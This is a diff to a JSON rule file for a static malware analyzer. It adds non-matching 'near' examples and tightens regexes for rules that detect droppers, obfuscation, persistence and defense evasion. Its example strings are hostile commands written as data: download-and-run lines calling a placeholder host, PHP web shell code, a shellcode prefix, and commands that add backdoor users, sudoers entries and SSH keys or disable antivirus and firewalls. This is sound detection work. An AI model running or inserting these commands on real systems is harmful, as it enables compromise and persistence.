@@ -1,6 +1,6 @@
 {
  "_readme": "Argos analyzer rules. Edit or add entries and reload analyze.html; no build step. Every script rule has: id (unique), title, cat (category), sev (info|low|medium|high|critical), attack (MITRE ATT&CK technique id), lang (list of language names or 'any'), re (JavaScript regular expression source), flags (usually 'i'), why (plain-language explanation shown to the user), ex (a harmless example string that the rule must match; the test suite checks it). The page never runs any sample; it only reads text and bytes. Static analysis is triage, not a verdict.",
- "version": 1,
+ "version": "1",
  "severity_weights": {
   "info": 0,
   "low": 5,
@@ -538,7 +538,8 @@
    "re": "\\.Download(?:String|File|Data)\\s*\\(",
    "flags": "i",
    "why": "The script fetches content from a remote server with .NET WebClient. Droppers do this, but so do many legitimate installers.",
-   "ex": "(New-Object Net.WebClient).DownloadFile('http://example.invalid/a.txt','a.txt')"
+   "ex": "(New-Object Net.WebClient).DownloadFile('http://example.invalid/a.txt','a.txt')",
+   "near": "Write-Host 'Copy the file from the share with Copy-Item'"
   },
   {
    "id": "dl_ps_iex_download",
@@ -552,7 +553,8 @@
    "re": "\\b(?:iex|invoke-expression)\\b[\\s\\S]{0,120}?(?:downloadstring|invoke-webrequest|\\biwr\\b|\\birm\\b|invoke-restmethod|net\\.webclient)|(?:downloadstring|invoke-webrequest|\\biwr\\b|\\birm\\b|invoke-restmethod)[\\s\\S]{0,120}?\\|\\s*(?:iex|invoke-expression)\\b",
    "flags": "i",
    "why": "Downloads text and runs it in memory in one step, the classic fileless loader pattern.",
-   "ex": "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/p.txt')"
+   "ex": "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/p.txt')",
+   "near": "Invoke-Expression is discouraged; use dot-sourcing instead"
   },
   {
    "id": "dl_ps_iwr",
@@ -566,7 +568,8 @@
    "re": "\\b(?:invoke-webrequest|invoke-restmethod|iwr|irm)\\b[^\\n]{0,200}https?://",
    "flags": "i",
    "why": "Fetches a remote file or page from PowerShell.",
-   "ex": "Invoke-WebRequest -Uri http://example.invalid/a.zip -OutFile a.zip"
+   "ex": "Invoke-WebRequest -Uri http://example.invalid/a.zip -OutFile a.zip",
+   "near": "Invoke-RestMethod is better than a web request for JSON APIs"
   },
   {
    "id": "dl_ps_bits",
@@ -580,7 +583,8 @@
    "re": "\\bstart-bitstransfer\\b",
    "flags": "i",
    "why": "Background Intelligent Transfer Service is often abused to download files quietly.",
-   "ex": "Start-BitsTransfer -Source http://example.invalid/a -Destination a"
+   "ex": "Start-BitsTransfer -Source http://example.invalid/a -Destination a",
+   "near": "Get-BitsTransfer | Format-List"
   },
   {
    "id": "ps_iex",
@@ -594,7 +598,8 @@
    "re": "(?:\\|\\s*(?:iex|invoke-expression)\\b|\\binvoke-expression\\s*[\\(\\$\\\"']|\\biex\\s*[\\(\\$])",
    "flags": "i",
    "why": "Runs a string as code. Needed by few honest scripts and by most obfuscated ones.",
-   "ex": "$x | IEX"
+   "ex": "$x | IEX",
+   "near": "$user = 'Alex'; Write-Host $user"
   },
   {
    "id": "sh_curl_pipe_sh",
@@ -608,7 +613,8 @@
    "re": "\\b(?:curl|wget)\\b[^\\n|]{0,200}\\|\\s*(?:sudo\\s+)?(?:ba|z|da|k)?sh\\b",
    "flags": "i",
    "why": "Fetches a script and runs it without saving or inspecting it.",
-   "ex": "curl -s http://example.invalid/i.sh | sh"
+   "ex": "curl -s http://example.invalid/i.sh | sh",
+   "near": "curl -sS https://example.invalid/api/status -o status.json"
   },
   {
    "id": "sh_download_chmod",
@@ -619,10 +625,11 @@
    "lang": [
     "any"
    ],
-   "re": "\\b(?:curl|wget)\\b[^\\n;&]*(?:-o|-O|>)\\s*\\S+[^\\n]{0,40}(?:;|&&)\\s*chmod\\s+\\+?[0-7x]+",
+   "re": "\\b(?:curl|wget)\\b[^\\n;&]{0,300}(?:-o|-O|>)\\s*\\S{1,200}[^\\n]{0,40}(?:;|&&)\\s*chmod\\s+\\+?[0-7x]+",
    "flags": "i",
    "why": "Typical Linux dropper sequence: fetch a file, mark it executable, run it.",
-   "ex": "wget http://example.invalid/a -O /tmp/a; chmod +x /tmp/a"
+   "ex": "wget http://example.invalid/a -O /tmp/a; chmod +x /tmp/a",
+   "near": "wget https://example.invalid/release.tar.gz -O release.tar.gz && tar xzf release.tar.gz"
   },
   {
    "id": "sh_chmod_tmp",
@@ -636,7 +643,8 @@
    "re": "\\bchmod\\s+(?:\\+x|[0-7]*[1357][0-7]{0,2})\\s+/(?:tmp|dev/shm|var/tmp)/",
    "flags": "i",
    "why": "Making a file in a world-writable directory executable is common in malware staging.",
-   "ex": "chmod 755 /tmp/runme"
+   "ex": "chmod 755 /tmp/runme",
+   "near": "chmod 755 ./build/output/script.sh"
   },
   {
    "id": "js_fetch_eval",
@@ -650,7 +658,8 @@
    "re": "(?:XMLHttpRequest|\\bfetch\\s*\\()[\\s\\S]{0,300}?(?:\\beval|\\bnew\\s+Function|\\bFunction)\\s*\\(",
    "flags": "",
    "why": "Fetches remote text and evaluates it as code.",
-   "ex": "fetch('http://example.invalid/x').then(r=>r.text()).then(t=>eval(t))"
+   "ex": "fetch('http://example.invalid/x').then(r=>r.text()).then(t=>eval(t))",
+   "near": "fetch('/api/data').then(r=>r.json()).then(d=>render(d))"
   },
   {
    "id": "js_wscript_shell",
@@ -664,7 +673,8 @@
    "re": "(?:new\\s+ActiveXObject|CreateObject)\\s*\\(\\s*[\\\"']WScript\\.Shell[\\\"']",
    "flags": "i",
    "why": "Script Host shell objects run programs. Common in .js/.vbs droppers.",
-   "ex": "var s = new ActiveXObject('WScript.Shell');"
+   "ex": "var s = new ActiveXObject('WScript.Shell');",
+   "near": "// the Windows Script Host is only named in this comment"
   },
   {
    "id": "vba_http_download",
@@ -678,7 +688,8 @@
    "re": "(?:\\bURLDownloadToFile[AW]?\\b|WinHttp\\.WinHttpRequest[\\s\\S]{0,400}(?:ADODB\\.Stream|\\.SaveToFile|\\.Run\\b|Shell)|(?:MSXML2\\.(?:Server)?XMLHTTP|Microsoft\\.XMLHTTP)[\\s\\S]{0,800}(?:ADODB\\.Stream|\\.SaveToFile|\\.Run\\b|Shell\\b|\\.Exec\\b)|ADODB\\.Stream[\\s\\S]{0,400}\\.SaveToFile)",
    "flags": "i",
    "why": "COM objects used to download and save a payload from macros and scripts.",
-   "ex": "Set x = CreateObject(\"MSXML2.XMLHTTP\")\nx.Open \"GET\", u\nSet s = CreateObject(\"ADODB.Stream\")\ns.SaveToFile p"
+   "ex": "Set x = CreateObject(\"MSXML2.XMLHTTP\")\nx.Open \"GET\", u\nSet s = CreateObject(\"ADODB.Stream\")\ns.SaveToFile p",
+   "near": "Set d = CreateObject(\"Scripting.Dictionary\")"
   },
   {
    "id": "vba_autoexec",
@@ -693,7 +704,8 @@
    "re": "\\b(?:Auto_?Open|AutoExec|AutoClose|Document_Open|Workbook_Open|Document_Close|Workbook_BeforeClose)\\b",
    "flags": "i",
    "why": "Runs when the document is opened or closed, the usual macro-malware trigger.",
-   "ex": "Sub AutoOpen()"
+   "ex": "Sub AutoOpen()",
+   "near": "Sub Calculate_Total()"
   },
   {
    "id": "vba_shell",
@@ -708,7 +720,8 @@
    "re": "\\bShell\\s*\\(?\\s*(?:[\\\"']|\\w+\\s*&)|\\bWScript\\.Shell\\b[\\s\\S]{0,60}\\.(?:Run|Exec)\\b|\\bShellExecute\\b",
    "flags": "i",
    "why": "Starts another program from a macro or script.",
-   "ex": "Shell(\"cmd.exe /c echo hello\")"
+   "ex": "Shell(\"cmd.exe /c echo hello\")",
+   "near": "MsgBox \"Shell script finished\""
   },
   {
    "id": "vba_drop_temp",
@@ -722,7 +735,8 @@
    "re": "\\bEnviron\\s*\\(\\s*[\\\"'](?:TEMP|TMP|APPDATA|USERPROFILE)[\\\"']\\s*\\)",
    "flags": "i",
    "why": "Paths in temp folders are where macro droppers save payloads.",
-   "ex": "p = Environ(\"TEMP\") & \"\\x.txt\""
+   "ex": "p = Environ(\"TEMP\") & \"\\x.txt\"",
+   "near": "p = ThisWorkbook.Path & \"\\data.csv\""
   },
   {
    "id": "php_eval_decode",
@@ -736,7 +750,8 @@
    "re": "\\b(?:eval|assert)\\s*\\(\\s*(?:base64_decode|gzinflate|gzuncompress|str_rot13|\\$_(?:POST|GET|REQUEST|COOKIE))",
    "flags": "i",
    "why": "The signature of a PHP web shell: code arriving from the request is executed.",
-   "ex": "eval(base64_decode($_POST['x']));"
+   "ex": "eval(base64_decode($_POST['x']));",
+   "near": "$data = json_decode($body, true);"
   },
   {
    "id": "php_system_request",
@@ -750,7 +765,8 @@
    "re": "\\b(?:system|shell_exec|passthru|exec|popen|proc_open)\\s*\\(\\s*\\$_(?:GET|POST|REQUEST|COOKIE)",
    "flags": "i",
    "why": "Executes whatever a remote visitor sends: a web shell.",
-   "ex": "system($_GET['c']);"
+   "ex": "system($_GET['c']);",
+   "near": "echo htmlspecialchars($_GET['name']);"
   },
   {
    "id": "py_exec_decode",
@@ -764,7 +780,8 @@
    "re": "\\b(?:exec|eval)\\s*\\(\\s*(?:base64\\.b64decode|zlib\\.decompress|marshal\\.loads|codecs\\.decode|bytes\\.fromhex|bytearray\\.fromhex)",
    "flags": "i",
    "why": "Decodes a hidden blob and runs it, a common Python loader trick.",
-   "ex": "exec(base64.b64decode('cHJpbnQoMSk='))"
+   "ex": "exec(base64.b64decode('cHJpbnQoMSk='))",
+   "near": "data = base64.b64decode(token).decode('utf-8')"
   },
   {
    "id": "py_fetch_exec",
@@ -775,10 +792,11 @@
    "lang": [
     "any"
    ],
-   "re": "(?:urlopen|requests\\.get)\\s*\\([^)]*\\)[\\s\\S]{0,100}\\.(?:read|text|content)[\\s\\S]{0,100}\\b(?:exec|eval)\\s*\\(|\\b(?:exec|eval)\\s*\\([^\\n]{0,80}(?:urlopen|requests\\.get)\\s*\\([^)]*\\)[^\\n]{0,40}\\.(?:read|text|content)",
+   "re": "(?:urlopen|requests\\.get)\\s*\\([^)\\n]{0,300}\\)[\\s\\S]{0,100}\\.(?:read|text|content)[\\s\\S]{0,100}\\b(?:exec|eval)\\s*\\(|\\b(?:exec|eval)\\s*\\([^\\n]{0,80}(?:urlopen|requests\\.get)\\s*\\([^)\\n]{0,300}\\)[^\\n]{0,40}\\.(?:read|text|content)",
    "flags": "i",
    "why": "Downloads text and runs it.",
-   "ex": "exec(urllib.request.urlopen('http://example.invalid/x').read())"
+   "ex": "exec(urllib.request.urlopen('http://example.invalid/x').read())",
+   "near": "html = urllib.request.urlopen('https://example.invalid/').read()"
   },
   {
    "id": "py_shell_true",
@@ -789,10 +807,11 @@
    "lang": [
     "any"
    ],
-   "re": "subprocess\\.(?:Popen|call|run|check_output|check_call)\\s*\\([^)\\n]*shell\\s*=\\s*True",
+   "re": "subprocess\\.(?:Popen|call|run|check_output|check_call)\\s*\\([^)\\n]{0,300}shell\\s*=\\s*True",
    "flags": "i",
    "why": "Spawns a shell. Common in honest build scripts, so only a weak signal.",
-   "ex": "subprocess.run('ls', shell=True)"
+   "ex": "subprocess.run('ls', shell=True)",
+   "near": "subprocess.run(['ls', '-l'], check=True)"
   },
   {
    "id": "py_os_system",
@@ -806,7 +825,8 @@
    "re": "\\bos\\.(?:system|popen)\\s*\\(",
    "flags": "i",
    "why": "Runs a command through the shell. Weak signal on its own.",
-   "ex": "os.system('echo hello')"
+   "ex": "os.system('echo hello')",
+   "near": "path = os.path.join('a', 'b')"
   },
   {
    "id": "ps_encoded_command",
@@ -820,7 +840,8 @@
    "re": "\\bpowershell(?:\\.exe)?\\b[^\\n]{0,600}\\s-(?:e|ec|enc|enco|encod|encode|encoded|encodedc\\w*)\\s+[A-Za-z0-9+/=]{16,}",
    "flags": "i",
    "why": "Runs a Base64 command so that its content is not readable on the command line. Argos decodes it below.",
-   "ex": "powershell -nop -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAaABpACcA"
+   "ex": "powershell -nop -enc VwByAGkAdABlAC0ASABvAHMAdAAgACcAaABpACcA",
+   "near": "powershell -File deploy.ps1 -Environment prod"
   },
   {
    "id": "ps_hidden_noprofile",
@@ -834,7 +855,8 @@
    "re": "\\s-(?:nop|noprofile)\\b[^\\n]{0,80}\\s-(?:w|win|windowstyle)\\s+hidden|\\s-(?:w|win|windowstyle)\\s+hidden\\b[^\\n]{0,80}\\s-(?:nop|noprofile)\\b",
    "flags": "i",
    "why": "Hides the console and skips profile scripts, typical for droppers.",
-   "ex": "powershell -NoP -W Hidden -Command Get-Date"
+   "ex": "powershell -NoP -W Hidden -Command Get-Date",
+   "near": "powershell -Command Get-Date"
   },
   {
    "id": "ps_exec_bypass",
@@ -848,7 +870,8 @@
    "re": "\\s-(?:ep|executionpolicy)\\s+(?:bypass|unrestricted)",
    "flags": "i",
    "why": "Disables the script-signing check for this run.",
-   "ex": "powershell -ExecutionPolicy Bypass -File x.ps1"
+   "ex": "powershell -ExecutionPolicy Bypass -File x.ps1",
+   "near": "Set-ExecutionPolicy RemoteSigned -Scope CurrentUser"
   },
   {
    "id": "ps_frombase64",
@@ -862,7 +885,8 @@
    "re": "\\[(?:System\\.)?Convert\\]::FromBase64String",
    "flags": "i",
    "why": "Decodes a hidden blob inside the script.",
-   "ex": "[Convert]::FromBase64String('AAAA')"
+   "ex": "[Convert]::FromBase64String('AAAA')",
+   "near": "[Convert]::ToBase64String($bytes)"
   },
   {
    "id": "ps_compression",
@@ -876,7 +900,8 @@
    "re": "System\\.IO\\.Compression\\.(?:GzipStream|DeflateStream)|IO\\.Compression\\.CompressionMode\\]::Decompress",
    "flags": "i",
    "why": "Often used to unpack a compressed hidden payload.",
-   "ex": "New-Object System.IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress)"
+   "ex": "New-Object System.IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress)",
+   "near": "Compress-Archive -Path .\\logs -DestinationPath logs.zip"
   },
   {
    "id": "ps_bxor",
@@ -890,7 +915,8 @@
    "re": "-bxor\\b",
    "flags": "i",
    "why": "XOR is a common cheap way to hide payload bytes.",
-   "ex": "$b -bxor 0x55"
+   "ex": "$b -bxor 0x55",
+   "near": "$flags = $a -band $b"
   },
   {
    "id": "ps_reverse_string",
@@ -904,7 +930,8 @@
    "re": "\\[\\s*-1\\s*\\.\\.\\s*-\\s*\\(?[^\\]\\n]{1,40}\\]|\\[array\\]::Reverse\\s*\\(",
    "flags": "i",
    "why": "Builds text backwards at run time so scanners do not see the command.",
-   "ex": "$s[-1..-($s.Length)] -join ''"
+   "ex": "$s[-1..-($s.Length)] -join ''",
+   "near": "Get-ChildItem | Sort-Object Name -Descending"
   },
   {
    "id": "ps_backtick",
@@ -918,7 +945,8 @@
    "re": "(?:[A-Za-z]`){3,}[A-Za-z]",
    "flags": "i",
    "why": "Inserting backticks inside words breaks keyword matching (i`e`x`).",
-   "ex": "i`n`v`o`k`e-expression"
+   "ex": "i`n`v`o`k`e-expression",
+   "near": "Get-ChildItem -Path C:\\Temp `\n  -Recurse"
   },
   {
    "id": "ps_format_obf",
@@ -932,7 +960,8 @@
    "re": "[\\\"'](?:\\{\\d+\\}){4,}[\\\"']\\s*-f\\b",
    "flags": "i",
    "why": "Reassembles a command from fragments with -f.",
-   "ex": "\"{1}{0}{2}{3}\" -f 'ex','i','a','b'"
+   "ex": "\"{1}{0}{2}{3}\" -f 'ex','i','a','b'",
+   "near": "'{0} files copied' -f $count"
   },
   {
    "id": "ps_string_concat",
@@ -946,7 +975,8 @@
    "re": "(?:[\\\"'][^\\\"'\\n]{1,6}[\\\"']\\s*\\+\\s*){5,}",
    "flags": "i",
    "why": "Splits a word into tiny pieces to hide it.",
-   "ex": "'I'+'n'+'v'+'o'+'k'+'e'+'-'+'X'"
+   "ex": "'I'+'n'+'v'+'o'+'k'+'e'+'-'+'X'",
+   "near": "$msg = 'Hello, ' + $name + '!'"
   },
   {
    "id": "ps_charcode",
@@ -960,7 +990,8 @@
    "re": "(?:\\[char\\]\\s*(?:0x[0-9a-f]+|\\d+)\\s*(?:\\+|,)\\s*){4,}",
    "flags": "i",
    "why": "Builds text from character codes.",
-   "ex": "[char]73+[char]69+[char]88+[char]32+[char]49"
+   "ex": "[char]73+[char]69+[char]88+[char]32+[char]49",
+   "near": "$c = [char]65"
   },
   {
    "id": "vba_chr_build",
@@ -974,7 +1005,8 @@
    "re": "(?:\\bchrw?\\$?\\s*\\(\\s*\\d+\\s*\\)\\s*[&+]\\s*){4,}",
    "flags": "i",
    "why": "Builds text from character codes so strings are not visible.",
-   "ex": "Chr(104) & Chr(116) & Chr(116) & Chr(112) & Chr(58)"
+   "ex": "Chr(104) & Chr(116) & Chr(116) & Chr(112) & Chr(58)",
+   "near": "msg = \"Line one\" & Chr(13) & Chr(10) & \"Line two\""
   },
   {
    "id": "js_fromcharcode",
@@ -988,7 +1020,8 @@
    "re": "String\\.fromCharCode\\s*\\((?:\\s*(?:0x[0-9a-f]+|\\d+)\\s*,){5,}",
    "flags": "i",
    "why": "Builds text from character codes.",
-   "ex": "String.fromCharCode(104,116,116,112,58,47)"
+   "ex": "String.fromCharCode(104,116,116,112,58,47)",
+   "near": "const c = String.fromCharCode(65)"
   },
   {
    "id": "js_eval_decode",
@@ -1002,7 +1035,8 @@
    "re": "\\beval\\s*\\(\\s*(?:unescape|atob|decodeURIComponent|String\\.fromCharCode|[a-z_$][\\w$]*\\.replace)",
    "flags": "i",
    "why": "Hides code and runs it at once.",
-   "ex": "eval(atob('YWxlcnQoMSk='))"
+   "ex": "eval(atob('YWxlcnQoMSk='))",
+   "near": "const s = atob(token); console.log(s)"
   },
   {
    "id": "js_function_ctor",
@@ -1016,7 +1050,8 @@
    "re": "\\bnew\\s+Function\\s*\\(|\\bFunction\\s*\\(\\s*[\\\"']return\\b",
    "flags": "",
    "why": "Builds executable code from text.",
-   "ex": "new Function('return 1')"
+   "ex": "new Function('return 1')",
+   "near": "function add(a, b) { return a + b }"
   },
   {
    "id": "js_document_write_unescape",
@@ -1030,7 +1065,8 @@
    "re": "document\\.write\\s*\\(\\s*unescape\\s*\\(",
    "flags": "i",
    "why": "Writes hidden markup into the page.",
-   "ex": "document.write(unescape('%3Cb%3E'))"
+   "ex": "document.write(unescape('%3Cb%3E'))",
+   "near": "document.write('<p>hello</p>')"
   },
   {
    "id": "vbs_execute_decode",
@@ -1044,7 +1080,8 @@
    "re": "\\b(?:Execute|ExecuteGlobal|Eval)\\s*\\(?\\s*(?:Chr|Replace|Mid|Unescape|Decode|StrReverse)\\w*\\s*\\(",
    "flags": "i",
    "why": "Runs text produced by string functions.",
-   "ex": "Execute(StrReverse(\"x\"))"
+   "ex": "Execute(StrReverse(\"x\"))",
+   "near": "Dim executeCount"
   },
   {
    "id": "hex_escape_blob",
@@ -1057,10 +1094,11 @@
    ],
    "re": "(?:\\\\x[0-9a-f]{2}){12,}|(?:0x[0-9a-f]{2}\\s*,\\s*){16,}",
    "flags": "i",
+   "not": "^(?:\\\\x[01][0-9a-f]){6}|^(?:0x[01][0-9a-f]\\s*,\\s*){6}",
+   "reject": "ascending",
    "why": "Bytes written as hex. Shellcode and hidden strings look like this.",
    "ex": "buf = \"\\xfc\\x48\\x83\\xe4\\xf0\\xe8\\xc0\\x00\\x00\\x00\\x41\\x51\\x41\\x50\\x52\\x51\\x56\\x48\\x31\\xd2\"",
-   "not": "^(?:\\\\x[01][0-9a-f]){6}|^(?:0x[01][0-9a-f]\\s*,\\s*){6}",
-   "reject": "ascending"
+   "near": "color = '\\x1b[31m' + msg + '\\x1b[0m'"
   },
   {
    "id": "sh_base64_exec",
@@ -1074,7 +1112,8 @@
    "re": "\\bbase64\\s+(?:-d|--decode)\\b[^\\n|]{0,100}\\|\\s*(?:ba|z)?sh\\b",
    "flags": "i",
    "why": "Hides a command in Base64 and runs it directly.",
-   "ex": "echo aGVsbG8= | base64 -d | sh"
+   "ex": "echo aGVsbG8= | base64 -d | sh",
+   "near": "echo $TOKEN | base64 -d > token.bin"
   },
   {
    "id": "sh_base64_decode",
@@ -1088,7 +1127,8 @@
    "re": "\\becho\\s+[\\\"']?[A-Za-z0-9+/=]{20,}[\\\"']?\\s*\\|\\s*base64\\s+(?:-d|--decode)",
    "flags": "i",
    "why": "Decodes a hidden string.",
-   "ex": "echo aGVsbG8gd29ybGQgaGVsbG8gd29ybGQ= | base64 -d"
+   "ex": "echo aGVsbG8gd29ybGQgaGVsbG8gd29ybGQ= | base64 -d",
+   "near": "base64 --help"
   },
   {
    "id": "sh_eval",
@@ -1102,7 +1142,8 @@
    "re": "\\beval\\s+[\\\"'$(`]",
    "flags": "i",
    "why": "Runs a built-up string as a command.",
-   "ex": "eval \"$cmd\""
+   "ex": "eval \"$cmd\"",
+   "near": "echo evaluate the score"
   },
   {
    "id": "per_schtasks",
@@ -1116,7 +1157,8 @@
    "re": "\\bschtasks(?:\\.exe)?\\b[^\\n]{0,600}\\s/create\\b",
    "flags": "i",
    "why": "Creates a task that survives reboot.",
-   "ex": "schtasks /create /tn Updater /tr notepad.exe /sc onlogon"
+   "ex": "schtasks /create /tn Updater /tr notepad.exe /sc onlogon",
+   "near": "schtasks /query /tn Updater"
   },
   {
    "id": "per_ps_scheduled_task",
@@ -1130,7 +1172,8 @@
    "re": "\\b(?:Register-ScheduledTask|New-ScheduledTask(?:Action|Trigger)|New-ScheduledTaskSettingsSet)\\b",
    "flags": "i",
    "why": "Creates a task that survives reboot.",
-   "ex": "Register-ScheduledTask -TaskName X -Action $a -Trigger $t"
+   "ex": "Register-ScheduledTask -TaskName X -Action $a -Trigger $t",
+   "near": "Get-ScheduledTask | Select-Object TaskName"
   },
   {
    "id": "per_run_key",
@@ -1141,10 +1184,11 @@
    "lang": [
     "any"
    ],
-   "re": "(?:HKCU|HKLM|HKEY_CURRENT_USER|HKEY_LOCAL_MACHINE)[\\\\:\\s]*(?:\\\\)?Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run(?:Once)?\\b",
+   "re": "(?:\\breg\\s+add|New-ItemProperty|Set-ItemProperty|RegWrite|Set-Item\\b)[^\\n]{0,300}CurrentVersion\\\\Run(?:Once)?\\b|CurrentVersion\\\\Run(?:Once)?\\b[^\\n]{0,200}(?:\\s/v\\s|-Name\\b|\\s/d\\s|-Value\\b)",
    "flags": "i",
    "why": "Programs listed here start at every logon.",
-   "ex": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /d x.exe"
+   "ex": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /d x.exe",
+   "near": "reg query HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"
   },
   {
    "id": "per_startup_folder",
@@ -1158,7 +1202,8 @@
    "re": "\\\\Start Menu\\\\Programs\\\\Startup\\\\",
    "flags": "i",
    "why": "Files here start at every logon.",
-   "ex": "copy x.exe \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\x.exe\""
+   "ex": "copy x.exe \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\x.exe\"",
+   "near": "dir \"%APPDATA%\\Microsoft\\Windows\\Start Menu\""
   },
   {
    "id": "per_cron",
@@ -1169,10 +1214,11 @@
    "lang": [
     "any"
    ],
-   "re": "\\bcrontab\\s+(?:-[a-z]\\s+)?[\\w/.-]*|/etc/cron(?:\\.d|tab|\\.daily|\\.hourly)\\b|/var/spool/cron\\b",
+   "re": "\\|\\s*crontab\\s+-|\\bcrontab\\s+(?!-[lreiu]\\b)[\\w/.~-]+|(?:>>?|\\btee\\b[^\\n|]{0,10}|\\bcp\\b[^\\n]{0,200}|\\bmv\\b[^\\n]{0,200})\\s*/etc/cron\\S*|/var/spool/cron/\\S+",
    "flags": "i",
    "why": "Adding cron entries makes code run on a schedule.",
-   "ex": "(crontab -l; echo '*/5 * * * * /tmp/x') | crontab -"
+   "ex": "(crontab -l; echo '*/5 * * * * /tmp/x') | crontab -",
+   "near": "crontab -l"
   },
   {
    "id": "per_service_sc",
@@ -1186,7 +1232,8 @@
    "re": "\\bsc(?:\\.exe)?\\s+(?:\\\\\\\\\\S+\\s+)?create\\s+\\S+[^\\n]{0,600}binpath|\\bNew-Service\\b",
    "flags": "i",
    "why": "Installs a service that starts on boot.",
-   "ex": "sc create Updater binPath= C:\\x.exe"
+   "ex": "sc create Updater binPath= C:\\x.exe",
+   "near": "sc query Spooler"
   },
   {
    "id": "per_systemd",
@@ -1200,7 +1247,8 @@
    "re": "/etc/systemd/system/[\\w.@-]+\\.service|\\bsystemctl\\s+(?:enable|daemon-reload)\\b",
    "flags": "i",
    "why": "Installs or enables a boot-time service.",
-   "ex": "systemctl enable updater.service"
+   "ex": "systemctl enable updater.service",
+   "near": "systemctl status nginx"
   },
   {
    "id": "per_shell_rc",
@@ -1214,7 +1262,8 @@
    "re": "(?:>>|\\btee\\s+-a)\\s*[~$\\w/.\\\"-]*(?:\\.bashrc|\\.bash_profile|\\.profile|\\.zshrc|rc\\.local|ld\\.so\\.preload)",
    "flags": "i",
    "why": "Code added to these files runs at logon or for every program.",
-   "ex": "echo '/tmp/x' >> ~/.bashrc"
+   "ex": "echo '/tmp/x' >> ~/.bashrc",
+   "near": "cat ~/.bashrc"
   },
   {
    "id": "per_wmi_subscription",
@@ -1228,7 +1277,8 @@
    "re": "__EventFilter|CommandLineEventConsumer|ActiveScriptEventConsumer|__FilterToConsumerBinding",
    "flags": "i",
    "why": "WMI subscriptions are a stealthy way to run code repeatedly.",
-   "ex": "Set-WmiInstance -Class __EventFilter"
+   "ex": "Set-WmiInstance -Class __EventFilter",
+   "near": "Get-WmiObject -Class Win32_OperatingSystem"
   },
   {
    "id": "per_authorized_keys",
@@ -1242,7 +1292,8 @@
    "re": ">>?\\s*[~\\w/.$\\\"-]*authorized_keys",
    "flags": "i",
    "why": "Adds an SSH key that gives the attacker permanent login.",
-   "ex": "echo ssh-rsa AAAA >> ~/.ssh/authorized_keys"
+   "ex": "echo ssh-rsa AAAA >> ~/.ssh/authorized_keys",
+   "near": "ls ~/.ssh"
   },
   {
    "id": "per_ifeo_winlogon",
@@ -1256,7 +1307,8 @@
    "re": "Image File Execution Options|CurrentVersion\\\\Winlogon\\\\(?:Shell|Userinit)",
    "flags": "i",
    "why": "These keys can replace or hook programs launched by Windows.",
-   "ex": "reg add \"HKLM\\...\\Image File Execution Options\\sethc.exe\""
+   "ex": "reg add \"HKLM\\...\\Image File Execution Options\\sethc.exe\"",
+   "near": "reg query \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\""
   },
   {
    "id": "per_user_add",
@@ -1270,7 +1322,8 @@
    "re": "\\bnet(?:1)?\\s+(?:user|localgroup)\\s+[^\\n]{0,600}/add\\b|\\buseradd\\b[^\\n]{0,600}(?:-o\\s+-u\\s*0|-G\\s+(?:sudo|wheel))|\\busermod\\s+-aG\\s+(?:sudo|wheel)",
    "flags": "i",
    "why": "Creates a backdoor account or gives one admin rights.",
-   "ex": "net user hax Passw0rd! /add"
+   "ex": "net user hax Passw0rd! /add",
+   "near": "net user"
   },
   {
    "id": "per_sudoers_suid",
@@ -1284,7 +1337,8 @@
    "re": "NOPASSWD:\\s*ALL|\\bchmod\\s+(?:u\\+s|[24]7\\d\\d|\\+s)\\b",
    "flags": "i",
    "why": "Grants silent root access.",
-   "ex": "echo 'u ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers"
+   "ex": "echo 'u ALL=(ALL) NOPASSWD: ALL' >> /etc/sudoers",
+   "near": "sudo -l"
   },
   {
    "id": "eva_defender_disable",
@@ -1298,7 +1352,8 @@
    "re": "\\bSet-MpPreference\\b[^\\n]{0,600}-Disable\\w+\\s+(?:\\$true|1)|DisableAntiSpyware|DisableRealtimeMonitoring",
    "flags": "i",
    "why": "Turns off antivirus protection so malware can run.",
-   "ex": "Set-MpPreference -DisableRealtimeMonitoring $true"
+   "ex": "Set-MpPreference -DisableRealtimeMonitoring $true",
+   "near": "Get-MpComputerStatus"
   },
   {
    "id": "eva_defender_exclusion",
@@ -1312,7 +1367,8 @@
    "re": "\\bAdd-MpPreference\\b[^\\n]{0,600}-Exclusion(?:Path|Process|Extension)|Windows Defender\\\\Exclusions\\\\(?:Paths|Processes|Extensions)",
    "flags": "i",
    "why": "Tells Defender not to scan a folder or process.",
-   "ex": "Add-MpPreference -ExclusionPath C:\\Temp"
+   "ex": "Add-MpPreference -ExclusionPath C:\\Temp",
+   "near": "Write-Host 'Review the list of antivirus exclusions with your admin'"
   },
   {
    "id": "eva_stop_security_service",
@@ -1326,7 +1382,8 @@
    "re": "\\b(?:sc(?:\\.exe)?\\s+(?:stop|config)\\s+(?:WinDefend|Sense|wscsvc|mpssvc|SecurityHealthService)|net\\s+stop\\s+\\\"?(?:WinDefend|Windows Defender|Security Center))|taskkill\\s+/f[^\\n]{0,600}/im\\s+(?:MsMpEng|avp|ekrn|mbam|SentinelAgent|CSFalcon\\w*|Sysmon\\w*)|(?:kill(?:all)?|pkill)\\s+(?:-\\w+\\s+)*[^\\n]{0,600}(?:falcon|wazuh|ossec|osqueryd|sentinelone|cbagent|auditd|clamd)",
    "flags": "i",
    "why": "Disables security tooling.",
-   "ex": "sc stop WinDefend"
+   "ex": "sc stop WinDefend",
+   "near": "sc query WinDefend"
   },
   {
    "id": "eva_firewall_off",
@@ -1340,7 +1397,8 @@
    "re": "\\bnetsh\\s+(?:adv)?firewall\\s+(?:set\\s+\\w+\\s+state\\s+off|add\\s+rule\\b[^\\n]{0,600}action=allow)|\\bufw\\s+disable\\b|\\biptables\\s+-F\\b",
    "flags": "i",
    "why": "Weakens the host firewall.",
-   "ex": "netsh advfirewall set allprofiles state off"
+   "ex": "netsh advfirewall set allprofiles state off",
